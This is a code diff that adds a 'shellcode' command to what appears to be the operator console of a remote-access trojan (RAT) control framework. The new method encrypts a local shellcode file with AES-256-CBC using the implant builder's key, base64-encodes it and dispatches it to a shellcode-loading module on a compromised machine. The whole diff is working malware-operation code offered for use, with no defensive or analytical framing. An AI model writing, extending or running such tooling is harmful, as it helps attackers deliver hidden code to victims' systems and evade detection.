@@ -655,6 +655,54 @@ class RatsMixin:
         else:
             warn(f"No response — run:  output {task_id}")
 
+    # ── shellcode (inline encrypted delivery) ─────────────────────────────────
+
+    def do_shellcode(self, arg):
+        """shellcode <local_path>  —  AES-encrypt and deliver shellcode inline to rat"""
+        if not self._need_rat(): return
+        local_path = arg.strip()
+        if not local_path:
+            err("Usage: shellcode <local_path>")
+            return
+        path = Path(local_path).expanduser()
+        if not path.exists():
+            err(f"File not found: {path}")
+            return
+
+        # Encrypt using build config key/IV
+        import sys as _sys
+        _builder_dir = Path(__file__).parent.parent / "builder"
+        if str(_builder_dir) not in _sys.path:
+            _sys.path.insert(0, str(_builder_dir))
+        try:
+            from bab.config import load_config as load_build_cfg
+            from Crypto.Cipher import AES
+            from Crypto.Util.Padding import pad as pkcs7_pad
+        except ImportError as e:
+            err(f"Missing dependency: {e}  —  run: pip install pycryptodome")
+            return
+
+        build_cfg = load_build_cfg()
+        key = build_cfg["key"].encode().ljust(32, b'\x00')[:32]
+        iv  = build_cfg["iv"].encode().ljust(16, b'\x00')[:16]
+        raw = path.read_bytes()
+        enc = AES.new(key, AES.MODE_CBC, iv).encrypt(pkcs7_pad(raw, AES.block_size))
+        payload = base64.b64encode(enc).decode()
+
+        s, url = self._session()
+        if not s: return
+        module_id = self._find_module_by_type(s, url, "shellcode_load_inline")
+        if not module_id: return
+
+        info(f"Shellcode: {len(raw):,} bytes  →  {len(enc):,} bytes AES-256-CBC encrypted")
+        task_id, _ = self._dispatch_task(s, url, module_id, {"payload": payload}, wait=False)
+        if task_id is None: return
+        ok(f"Shellcode dispatched  {grey(task_id)}")
+        info(f"Check result:  output {task_id}")
+
+    def complete_shellcode(self, text, line, begidx, endidx):
+        return self._path_complete(text, line, begidx)
+
     # ── upload ────────────────────────────────────────────────────────────────
 
     def do_upload(self, arg):
